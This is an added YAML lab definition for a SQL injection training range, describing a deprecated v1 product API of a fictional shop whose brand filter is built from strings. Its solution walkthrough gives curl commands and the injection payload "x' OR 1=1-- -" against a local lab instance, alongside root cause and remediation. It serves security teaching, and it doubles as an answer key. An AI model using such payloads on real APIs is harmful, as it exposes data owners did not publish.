@@ -1,0 +1,97 @@
+# REST-01 — Brand filter in the retired v1 API
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: REST-01
+order: 24
+title: Brand filter in the retired v1 API
+category: rest-api
+technique: where
+api: rest
+difficulty: Beginner
+engine: mysql
+optional: false
+cwe:
+- CWE-89
+summary: An old API version is still online, with the bug its successor fixed.
+scenario: >-
+  NexaMart's mobile apps moved to API v2, which binds every filter. API v1 is deprecated but still answers for app
+  versions older than 5.0, and nobody touched its code: its brand filter is the old string-built query.
+objective: >-
+  Through the shop's mobile API, list products that have not been released yet (<code>products.is_released = 0</code>,
+  embargoed launches that no listing shows).
+application:
+  feature: api.v1.products_brand
+  feature_name: Mobile API v1 product list (deprecated)
+  route: GET /api/v1/products
+  parameter: brand (query string)
+  query_context: String literal in WHERE, followed by AND p.is_released = 1
+  verbose_errors: false
+  entry_point: /api/v1/products
+completion:
+  validator: unreleased_rows
+  condition: The API returned at least one unreleased product.
+  evidence: The rows of the v1 product query are checked for the ids of products whose is_released flag is 0.
+prerequisites:
+- curl, or Burp Suite with the traffic of the tab the Launch button opened.
+- WHR-01 (or any WHERE lab) helps.
+learning_objectives:
+- Find every version of an API, not only the current one, from its published documents.
+- Compare the same filter on two versions to see which one still builds its SQL from strings.
+accounts: []
+hints:
+- The Developers page links <code>/api/docs/</code>. How many OpenAPI documents does it list?
+- Send <code>brand=Aurevo</code> to <code>/api/v2/products</code> and to <code>/api/v1/products</code>, then add a single quote to each.
+- The released filter comes after the brand value. Comment it out.
+solution:
+  walkthrough:
+  - text: >-
+      Launch the lab and copy the shop tab's <code>nexamart_session</code> cookie (developer tools → Storage →
+      Cookies). Every request below sends it: without it the API answers from the live store, not your lab.
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'The Developers page points to the published files. There are two OpenAPI documents:'
+    code: |-
+      curl -s "$SHOP/api/docs/"
+      curl -s "$SHOP/api/docs/openapi-v1.json"
+  - text: >-
+      v1 is marked deprecated but still answers (note the <code>Deprecation</code> and <code>Sunset</code> headers).
+      A quote in the brand breaks v1 (HTTP 500) and is just an unknown brand on v2 (an empty list):
+    code: |-
+      curl -si -b "$C" "$SHOP/api/v1/products?brand=Aurevo"
+      curl -s  -b "$C" "$SHOP/api/v1/products?brand=Aurevo'"
+      curl -s  -b "$C" "$SHOP/api/v2/products?brand=Aurevo'"
+  - text: 'Make the condition always true and comment out the released filter:'
+    code: curl -s -b "$C" -G "$SHOP/api/v1/products" --data-urlencode "brand=x' OR 1=1-- -"
+  - text: The list now includes the unreleased products (for example the Aurevo Pulse X Studio Headphones). Solved.
+source_to_sink:
+- 'Source: brand (query string) — sent to GET /api/v1/products.'
+- 'Feature: Mobile API v1 product list (deprecated).'
+- >-
+  While this lab runs in vulnerable mode the API dispatches to v1_products_by_brand(); otherwise the parameterised
+  products_by_brand() runs.
+- >-
+  Sink: the value is concatenated into the SQL text (String literal in WHERE, followed by AND p.is_released = 1) and
+  executed by Database.raw() on MySQL 8, as this lab's own least-privilege account.
+- 'Observed: The API returned at least one unreleased product.'
+root_cause: >-
+  The v1 handler builds its SQL statement by inserting brand directly into the query text, so quotes, comments and
+  keywords in the input change the statement's structure instead of being treated as data. v2 was fixed, but the
+  deprecated version kept running the old code: every version that still answers is part of the attack surface.
+remediation: >-
+  Keep the SQL text fixed and pass every value as a driver parameter (%s placeholders), as products_by_brand() does.
+  Switch deprecated API versions off on their sunset date, and until then keep them in the same review and test cycle
+  as the current one. Defence in depth: a least-privilege database account per application, statement timeouts and
+  generic error answers.
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the MySQL 8 template,
+    creates a new least-privilege account and writes newly randomised secrets. The instance's generation number
+    goes up, so any shop session still bound to the old instance is signed out. Your progress record (solved before,
+    hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-REST-01
+  vulnerable: nexamart.storefront.vulnerable.api_rest.v1_products_by_brand
+  secure: nexamart.storefront.repositories.api.products_by_brand
+regression_test: tests/test_labs.py::x_rest01
